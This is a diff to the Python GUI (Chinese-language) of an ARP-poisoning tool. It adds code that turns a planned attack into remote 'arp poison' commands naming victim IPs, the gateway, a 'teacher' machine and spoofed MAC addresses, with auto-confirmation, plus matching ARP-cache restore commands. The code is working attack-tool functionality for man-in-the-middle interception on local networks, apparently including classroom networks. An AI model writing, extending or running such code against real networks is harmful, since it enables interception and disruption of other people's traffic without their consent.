@@ -178,12 +178,14 @@ class ArpTab(ttk.Frame):
 
     # ---- 动作 ----------------------------------------------------------
     def dry(self):
-        if self.app.remote_ask('ARP 试运行/扫描', 'arp scan --cidr 192.168.1.0/24'):
-            return
         plan = self._plan or {}
         if not plan.get("ok"):
             self.log("还不能试运行：" + "；".join(plan.get("problems") or ["计划无效"]),
                      "warn")
+            return
+        argv = self._remote_poison_argv(plan, ["--dry-run"])
+        if argv and self.app.run_remote(argv, on_log=self.log,
+                                        label="ARP 试运行（远端）"):
             return
         row = self.target.iface() or {}
         try:
@@ -198,8 +200,6 @@ class ArpTab(ttk.Frame):
         self.log("只是构造，没发出去。确认无误再点「开始投毒」。", "dim")
 
     def start(self):
-        if self.app.remote_ask('ARP 投毒', 'arp poison --targets 192.168.1.10 --gateway 192.168.1.1'):
-            return
         if self._poisoning:
             self.log("已经在投毒中，先点「停止」", "warn")
             return
@@ -218,6 +218,10 @@ class ArpTab(ttk.Frame):
             self.log("没有可用网卡", "err")
             return
         if not self.app.confirm(self._confirm_text(plan)):
+            return
+        argv = self._remote_poison_argv(plan)
+        if argv and self.app.run_remote(argv, on_log=self.log,
+                                        label="ARP 投毒（远端）"):
             return
         interval = self._number(self.v_interval.get(), 2.0)
         count = int(self._number(self.v_count.get(), 0))
@@ -250,6 +254,73 @@ class ArpTab(ttk.Frame):
         """计划是否只差 MAC（是的话值得先自动解析再重算）。"""
         problems = (self._plan or {}).get("problems") or []
         return any("MAC" in one for one in problems)
+
+    # ---- 远端等价命令（1.33.0） ------------------------------------------
+    def _remote_poison_argv(self, plan, extra=()):
+        """把**已经算好的计划**翻成 arp poison 参数：目标/场景/网卡/节奏全取自页面。
+
+        写死示例 IP 的时代过去了：勾了 100 台就必须带 100 台，场景与网卡也得一致，
+        否则远端与本地跑的根本不是同一件事。
+        """
+        victims = []
+        for one in plan.get("dirs") or []:
+            ip = (one.get("victim_ip") or "").strip()
+            if ip and ip not in victims:
+                victims.append(ip)
+        if not victims:
+            return []
+        ctx = self.target.context()
+        row = self.target.iface() or {}
+        argv = ["arp", "poison", "--scene", self.scene.key(),
+                "--victim", ",".join(victims)]
+        if row.get("device"):
+            argv += ["--iface", row["device"]]
+        if ctx.get("gateway_ip"):
+            argv += ["--gateway", ctx["gateway_ip"]]
+        if ctx.get("gateway_mac"):
+            argv += ["--gateway-mac", ctx["gateway_mac"]]
+        if ctx.get("teacher_ip"):
+            argv += ["--teacher", ctx["teacher_ip"]]
+        if ctx.get("teacher_mac"):
+            argv += ["--teacher-mac", ctx["teacher_mac"]]
+        if ctx.get("custom_ip"):
+            argv += ["--spoof", ctx["custom_ip"]]
+        if ctx.get("custom_mac"):
+            argv += ["--spoof-mac", ctx["custom_mac"]]
+        argv += ["--interval", str(self._number(self.v_interval.get(), 2.0))]
+        count = int(self._number(self.v_count.get(), 0))
+        if count:
+            argv += ["--count", str(count)]
+        argv += list(extra)
+        argv.append("--yes")
+        return argv
+
+    def _restore_remote(self, dirs, row):
+        """远端恢复：每个被冒充的 IP 发一条 arp restore，受害机列表取自计划。"""
+        victims, spoofs = [], {}
+        for one in dirs:
+            ip = (one.get("victim_ip") or "").strip()
+            if ip and ip not in victims:
+                victims.append(ip)
+            spoof = (one.get("spoof_ip") or "").strip()
+            if spoof:
+                spoofs.setdefault(spoof, one.get("real_mac") or "")
+        if not victims or not spoofs:
+            self.log("计划里没有可恢复的方向", "warn")
+            return
+        self.log("远端恢复 %d 个方向（%d 个被冒充的地址）…"
+                 % (len(dirs), len(spoofs)), "info")
+        for spoof, real in sorted(spoofs.items()):
+            argv = ["arp", "restore", "--victim", ",".join(victims),
+                    "--spoof", spoof]
+            if real:
+                argv += ["--spoof-mac", real]
+            if row.get("device"):
+                argv += ["--iface", row["device"]]
+            argv += ["--repeat", "3"]
+            self.app.run_remote(argv, on_log=self.log,
+                                label="恢复 ARP 缓存 %s" % spoof)
+        self.run.set_progress("远端恢复已下发", "#1e7b34")
 
     def _confirm_text(self, plan):
         lines = [plan.get("summary", ""), ""]
@@ -315,6 +386,9 @@ class ArpTab(ttk.Frame):
             return
         if row is None:
             self.log("没有可用网卡，无法恢复", "err")
+            return
+        if self.app.executor.remote:
+            self._restore_remote(dirs, row)
             return
         self.log("正在恢复 %d 个方向…" % len(dirs), "info")
 
